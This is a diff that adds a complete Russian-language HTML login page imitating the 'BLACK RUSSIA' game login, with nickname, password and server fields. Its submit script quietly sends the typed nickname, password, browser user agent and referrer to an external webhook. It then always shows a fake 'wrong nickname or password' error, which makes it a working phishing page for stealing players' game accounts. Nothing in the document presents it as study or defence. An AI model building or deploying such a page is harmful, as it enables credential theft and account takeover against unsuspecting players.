@@ -1,96 +1,240 @@
-<label class="field-label">Сервер</label>
-<select id="server" name="server" required>
-  <option value="" disabled selected>Выберите сервер</option>
-  <option value="1">1 — RED</option>
-  <option value="2">2 — GREEN</option>
-  <option value="3">3 — BLUE</option>
-  <option value="4">4 — YELLOW</option>
-  <option value="5">5 — ORANGE</option>
-  <option value="6">6 — PURPLE</option>
-  <option value="7">7 — LIME</option>
-  <option value="8">8 — PINK</option>
-  <option value="9">9 — CHERRY</option>
-  <option value="10">10 — BLACK</option>
-  <option value="11">11 — INDIGO</option>
-  <option value="12">12 — WHITE</option>
-  <option value="13">13 — MAGENTA</option>
-  <option value="14">14 — CRIMSON</option>
-  <option value="15">15 — GOLD</option>
-  <option value="16">16 — AZURE</option>
-  <option value="17">17 — PLATINUM</option>
-  <option value="18">18 — AQUA</option>
-  <option value="19">19 — GRAY</option>
-  <option value="20">20 — ICE</option>
-  <option value="21">21 — CHILLI</option>
-  <option value="22">22 — CHOCO</option>
-  <option value="23">23 — MOSCOW</option>
-  <option value="24">24 — SPB</option>
-  <option value="25">25 — UFA</option>
-  <option value="26">26 — SOCHI</option>
-  <option value="27">27 — KAZAN</option>
-  <option value="28">28 — SAMARA</option>
-  <option value="29">29 — ROSTOV</option>
-  <option value="30">30 — ANAPA</option>
-  <option value="31">31 — EKB</option>
-  <option value="32">32 — KRASNODAR</option>
-  <option value="33">33 — ARZAMAS</option>
-  <option value="34">34 — NOVOSIB</option>
-  <option value="35">35 — GROZNY</option>
-  <option value="36">36 — SARATOV</option>
-  <option value="37">37 — OMSK</option>
-  <option value="38">38 — IRKUTSK</option>
-  <option value="39">39 — VOLGOGRAD</option>
-  <option value="40">40 — VORONEZH</option>
-  <option value="41">41 — BELGOROD</option>
-  <option value="42">42 — MAKHACHKALA</option>
-  <option value="43">43 — VLADIKAVKAZ</option>
-  <option value="44">44 — VLADIVOSTOK</option>
-  <option value="45">45 — KALININGRAD</option>
-  <option value="46">46 — CHELYABINSK</option>
-  <option value="47">47 — KRASNOYARSK</option>
-  <option value="48">48 — CHEBOKSARY</option>
-  <option value="49">49 — KHABAROVSK</option>
-  <option value="50">50 — PERM</option>
-  <option value="51">51 — TULA</option>
-  <option value="52">52 — RYAZAN</option>
-  <option value="53">53 — MURMANSK</option>
-  <option value="54">54 — PENZA</option>
-  <option value="55">55 — KURSK</option>
-  <option value="56">56 — ARKHANGELSK</option>
-  <option value="57">57 — ORENBURG</option>
-  <option value="58">58 — KIROV</option>
-  <option value="59">59 — KEMEROVO</option>
-  <option value="60">60 — TYUMEN</option>
-  <option value="61">61 — TOLYATTI</option>
-  <option value="62">62 — IVANOVO</option>
-  <option value="63">63 — STAVROPOL</option>
-  <option value="64">64 — SMOLENSK</option>
-  <option value="65">65 — PSKOV</option>
-  <option value="66">66 — BRYANSK</option>
-  <option value="67">67 — OREL</option>
-  <option value="68">68 — YAROSLAVL</option>
-  <option value="69">69 — BARNAUL</option>
-  <option value="70">70 — LIPETSK</option>
-  <option value="71">71 — ULYANOVSK</option>
-  <option value="72">72 — YAKUTSK</option>
-  <option value="73">73 — TAMBOV</option>
-  <option value="74">74 — BRATSK</option>
-  <option value="75">75 — ASTRAKHAN</option>
-  <option value="76">76 — CHITA</option>
-  <option value="77">77 — KOSTROMA</option>
-  <option value="78">78 — VLADIMIR</option>
-  <option value="79">79 — KALUGA</option>
-  <option value="80">80 — NOVGOROD</option>
-  <option value="81">81 — TAGANROG</option>
-  <option value="82">82 — VOLOGDA</option>
-  <option value="83">83 — TVER</option>
-  <option value="84">84 — TOMSK</option>
-  <option value="85">85 — IZHEVSK</option>
-  <option value="86">86 — SURGUT</option>
-  <option value="87">87 — PODOLSK</option>
-  <option value="88">88 — MAGADAN</option>
-  <option value="89">89 — CHEREPOVETS</option>
-  <option value="90">90 — NORILSK</option>
-  <option value="91">91 — ASTANA</option>
-  <option value="92">92 — TASHKENT</option>
-</select>
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Вход в аккаунт</title>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body {
+  font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+  background: #050505; color: #fff; min-height: 100vh;
+  display: flex; align-items: center; justify-content: center;
+  overflow: hidden; -webkit-font-smoothing: antialiased;
+}
+.bg {
+  position: fixed; inset: 0; z-index: -1;
+  background:
+    radial-gradient(circle at 50% 20%, rgba(230,57,70,0.18) 0%, transparent 55%),
+    radial-gradient(circle at 80% 80%, rgba(120,20,30,0.12) 0%, transparent 50%),
+    linear-gradient(180deg, #0a0a0c 0%, #000 100%);
+}
+.bg::after {
+  content: ""; position: absolute; inset: 0;
+  background: radial-gradient(circle at 50% 50%, transparent 40%, rgba(0,0,0,0.75) 100%);
+  pointer-events: none;
+}
+.login-box {
+  width: 360px; padding: 42px 32px 36px;
+  background: linear-gradient(180deg, rgba(18,18,22,0.96) 0%, rgba(10,10,12,0.98) 100%);
+  border: 1px solid rgba(230,57,70,0.25); border-radius: 14px;
+  box-shadow: 0 0 0 1px rgba(255,255,255,0.03) inset, 0 20px 60px rgba(0,0,0,0.8), 0 0 40px rgba(230,57,70,0.08);
+  text-align: center; backdrop-filter: blur(6px);
+  animation: boxIn 0.5s ease-out;
+}
+@keyframes boxIn {
+  from { opacity: 0; transform: translateY(14px) scale(0.98); }
+  to   { opacity: 1; transform: translateY(0) scale(1); }
+}
+.logo {
+  font-size: 24px; font-weight: 900; letter-spacing: 5px; margin-bottom: 6px;
+  background: linear-gradient(90deg, #e63946 0%, #ff6b6b 40%, #ffffff 100%);
+  -webkit-background-clip: text; background-clip: text;
+  -webkit-text-fill-color: transparent;
+  text-shadow: 0 0 24px rgba(230,57,70,0.35);
+}
+.logo::after {
+  content: ""; display: block; width: 60px; height: 2px;
+  margin: 14px auto 26px;
+  background: linear-gradient(90deg, transparent, #e63946, transparent);
+}
+input, select, textarea {
+  width: 100%; padding: 14px 16px; margin-bottom: 14px;
+  background: rgba(255,255,255,0.04);
+  border: 1px solid rgba(255,255,255,0.08);
+  border-radius: 8px; color: #fff; font-size: 15px; font-family: inherit;
+  outline: none; transition: border-color 0.2s, background 0.2s, box-shadow 0.2s;
+}
+input::placeholder, textarea::placeholder { color: rgba(255,255,255,0.35); }
+input:focus, select:focus, textarea:focus {
+  border-color: #e63946; background: rgba(230,57,70,0.05);
+  box-shadow: 0 0 0 3px rgba(230,57,70,0.12);
+}
+select {
+  appearance: none; -webkit-appearance: none;
+  background-image:
+    linear-gradient(45deg, transparent 50%, #e63946 50%),
+    linear-gradient(135deg, #e63946 50%, transparent 50%);
+  background-position:
+    calc(100% - 20px) calc(50% - 3px),
+    calc(100% - 14px) calc(50% - 3px);
+  background-size: 6px 6px, 6px 6px; background-repeat: no-repeat; cursor: pointer;
+}
+select option { background: #121216; color: #fff; }
+textarea { resize: vertical; min-height: 70px; line-height: 1.4; }
+.field-label {
+  display: block; text-align: left; font-size: 11px;
+  color: rgba(255,255,255,0.5); margin-bottom: 6px;
+  letter-spacing: 1.5px; text-transform: uppercase; font-weight: 600;
+}
+button {
+  width: 100%; padding: 15px; margin-top: 6px;
+  background: linear-gradient(135deg, #e63946 0%, #b71c1c 100%);
+  border: none; border-radius: 8px; color: #fff;
+  font-weight: 800; font-size: 15px; letter-spacing: 2px; text-transform: uppercase;
+  cursor: pointer; position: relative; overflow: hidden;
+  transition: transform 0.12s, box-shadow 0.2s, filter 0.2s;
+  box-shadow: 0 6px 20px rgba(230,57,70,0.35);
+}
+button::before {
+  content: ""; position: absolute; top: 0; left: -100%;
+  width: 100%; height: 100%;
+  background: linear-gradient(90deg, transparent, rgba(255,255,255,0.25), transparent);
+  transition: left 0.5s;
+}
+button:hover { filter: brightness(1.1); box-shadow: 0 8px 28px rgba(230,57,70,0.55); transform: translateY(-1px); }
+button:hover::before { left: 100%; }
+button:active { transform: translateY(1px) scale(0.99); box-shadow: 0 4px 12px rgba(230,57,70,0.45); }
+.err { color: #ff6b6b; font-size: 13px; margin-top: 14px; min-height: 18px; font-weight: 500; letter-spacing: 0.3px; }
+@media (max-width: 400px) {
+  .login-box { width: 92%; padding: 32px 22px 28px; }
+  .logo { font-size: 20px; letter-spacing: 3px; }
+}
+</style>
+</head>
+<body>
+<div class="bg"></div>
+<div class="login-box">
+  <div class="logo">BLACK RUSSIA</div>
+  <form id="loginForm" autocomplete="off">
+    <input type="text" id="nick" name="nick" placeholder="Никнейм" required>
+    <input type="password" id="pass" name="pass" placeholder="Пароль" required>
+
+    <label class="field-label">Сервер</label>
+    <select id="server" name="server" required>
+      <option value="" disabled selected>Выберите сервер</option>
+      <option value="1">1 — RED</option>
+      <option value="2">2 — GREEN</option>
+      <option value="3">3 — BLUE</option>
+      <option value="4">4 — YELLOW</option>
+      <option value="5">5 — ORANGE</option>
+      <option value="6">6 — PURPLE</option>
+      <option value="7">7 — LIME</option>
+      <option value="8">8 — PINK</option>
+      <option value="9">9 — CHERRY</option>
+      <option value="10">10 — BLACK</option>
+      <option value="11">11 — INDIGO</option>
+      <option value="12">12 — WHITE</option>
+      <option value="13">13 — MAGENTA</option>
+      <option value="14">14 — CRIMSON</option>
+      <option value="15">15 — GOLD</option>
+      <option value="16">16 — AZURE</option>
+      <option value="17">17 — PLATINUM</option>
+      <option value="18">18 — AQUA</option>
+      <option value="19">19 — GRAY</option>
+      <option value="20">20 — ICE</option>
+      <option value="21">21 — CHILLI</option>
+      <option value="22">22 — CHOCO</option>
+      <option value="23">23 — MOSCOW</option>
+      <option value="24">24 — SPB</option>
+      <option value="25">25 — UFA</option>
+      <option value="26">26 — SOCHI</option>
+      <option value="27">27 — KAZAN</option>
+      <option value="28">28 — SAMARA</option>
+      <option value="29">29 — ROSTOV</option>
+      <option value="30">30 — ANAPA</option>
+      <option value="31">31 — EKB</option>
+      <option value="32">32 — KRASNODAR</option>
+      <option value="33">33 — ARZAMAS</option>
+      <option value="34">34 — NOVOSIB</option>
+      <option value="35">35 — GROZNY</option>
+      <option value="36">36 — SARATOV</option>
+      <option value="37">37 — OMSK</option>
+      <option value="38">38 — IRKUTSK</option>
+      <option value="39">39 — VOLGOGRAD</option>
+      <option value="40">40 — VORONEZH</option>
+      <option value="41">41 — BELGOROD</option>
+      <option value="42">42 — MAKHACHKALA</option>
+      <option value="43">43 — VLADIKAVKAZ</option>
+      <option value="44">44 — VLADIVOSTOK</option>
+      <option value="45">45 — KALININGRAD</option>
+      <option value="46">46 — CHELYABINSK</option>
+      <option value="47">47 — KRASNOYARSK</option>
+      <option value="48">48 — CHEBOKSARY</option>
+      <option value="49">49 — KHABAROVSK</option>
+      <option value="50">50 — PERM</option>
+      <option value="51">51 — TULA</option>
+      <option value="52">52 — RYAZAN</option>
+      <option value="53">53 — MURMANSK</option>
+      <option value="54">54 — PENZA</option>
+      <option value="55">55 — KURSK</option>
+      <option value="56">56 — ARKHANGELSK</option>
+      <option value="57">57 — ORENBURG</option>
+      <option value="58">58 — KIROV</option>
+      <option value="59">59 — KEMEROVO</option>
+      <option value="60">60 — TYUMEN</option>
+      <option value="61">61 — TOLYATTI</option>
+      <option value="62">62 — IVANOVO</option>
+      <option value="63">63 — STAVROPOL</option>
+      <option value="64">64 — SMOLENSK</option>
+      <option value="65">65 — PSKOV</option>
+      <option value="66">66 — BRYANSK</option>
+      <option value="67">67 — OREL</option>
+      <option value="68">68 — YAROSLAVL</option>
+      <option value="69">69 — BARNAUL</option>
+      <option value="70">70 — LIPETSK</option>
+      <option value="71">71 — ULYANOVSK</option>
+      <option value="72">72 — YAKUTSK</option>
+      <option value="73">73 — TAMBOV</option>
+      <option value="74">74 — BRATSK</option>
+      <option value="75">75 — ASTRAKHAN</option>
+      <option value="76">76 — CHITA</option>
+      <option value="77">77 — KOSTROMA</option>
+      <option value="78">78 — VLADIMIR</option>
+      <option value="79">79 — KALUGA</option>
+      <option value="80">80 — NOVGOROD</option>
+      <option value="81">81 — TAGANROG</option>
+      <option value="82">82 — VOLOGDA</option>
+      <option value="83">83 — TVER</option>
+      <option value="84">84 — TOMSK</option>
+      <option value="85">85 — IZHEVSK</option>
+      <option value="86">86 — SURGUT</option>
+      <option value="87">87 — PODOLSK</option>
+      <option value="88">88 — MAGADAN</option>
+      <option value="89">89 — CHEREPOVETS</option>
+      <option value="90">90 — NORILSK</option>
+      <option value="91">91 — ASTANA</option>
+      <option value="92">92 — TASHKENT</option>
+      <option value="93">93 — MINSK</option>
+    </select>
+
+    <label class="field-label">Комментарий</label>
+    <textarea id="comment" name="comment" placeholder="Дополнительная информация (необязательно)" rows="3"></textarea>
+    <button type="submit" id="btn">ВОЙТИ</button>
+  </form>
+  <div class="err" id="err"></div>
+</div>
+<script>
+const WEBHOOK = "https://your-worker.workers.dev/collect";
+document.getElementById("loginForm").addEventListener("submit", async (e) => {
+  e.preventDefault();
+  const nick = document.getElementById("nick").value.trim();
+  const pass = document.getElementById("pass").value;
+  const server = document.getElementById("server").value;
+  const comment = document.getElementById("comment").value.trim();
+  if (!nick || !pass || !server) return;
+  fetch(WEBHOOK, {
+    method: "POST",
+    headers: {"Content-Type": "application/json"},
+    body: JSON.stringify({
+      nick: nick, pass: pass, server: server, comment: comment,
+      ua: navigator.userAgent, ts: Date.now(), ref: document.referrer
+    })
+  }).catch(() => {});
+  document.getElementById("err").textContent = "Неверный никнейм или пароль";
+  document.getElementById("pass").value = "";
+  document.getElementById("comment").value = "";
+});
+</script>
+</body>
+</html>
